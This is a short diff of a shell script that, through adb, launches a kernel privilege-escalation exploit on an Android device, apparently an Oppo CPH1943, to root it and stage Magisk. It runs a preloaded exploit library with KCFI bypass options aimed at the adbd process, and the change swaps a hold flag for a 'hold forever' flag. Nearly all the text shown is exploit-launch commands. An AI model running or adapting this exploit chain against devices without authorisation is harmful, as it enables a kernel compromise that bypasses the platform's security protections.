@@ -55,7 +55,7 @@ echo "[*] Magisk binaries staged in $PKG"
 # 3) run the exploit (one punch per boot)
 PID=$(adb -s "$SER" shell pidof adbd | tr -d '\r')
 [ -n "$PID" ] || die "adbd pid not found"
-adb -s "$SER" shell "cd /data/local/tmp && rm -f $TAG.log && (setsid sh -c \"env LD_PRELOAD=./preload_cph1943.so KCFI_UNLOCK_CHAIN=early KCFI_MAX_ATTEMPTS=1 KCFI_FOPS_RW=file KCFI_WRITE_ROOT=1 KCFI_HOLD=1 KCFI_G29=1 KCFI_SID_PID=$PID id > $TAG.log 2>&1; echo EXIT=\\\$? >> $TAG.log\" </dev/null >/dev/null 2>&1 &)"
+adb -s "$SER" shell "cd /data/local/tmp && rm -f $TAG.log && (setsid sh -c \"env LD_PRELOAD=./preload_cph1943.so KCFI_UNLOCK_CHAIN=early KCFI_MAX_ATTEMPTS=1 KCFI_FOPS_RW=file KCFI_WRITE_ROOT=1 KCFI_HOLD_FOREVER=1 KCFI_G29=1 KCFI_SID_PID=$PID id > $TAG.log 2>&1; echo EXIT=\\\$? >> $TAG.log\" </dev/null >/dev/null 2>&1 &)"
 echo "[*] exploit launched (adbd=$PID), waiting for DONE ..."
 OK=0
 for i in $(seq 1 45); do
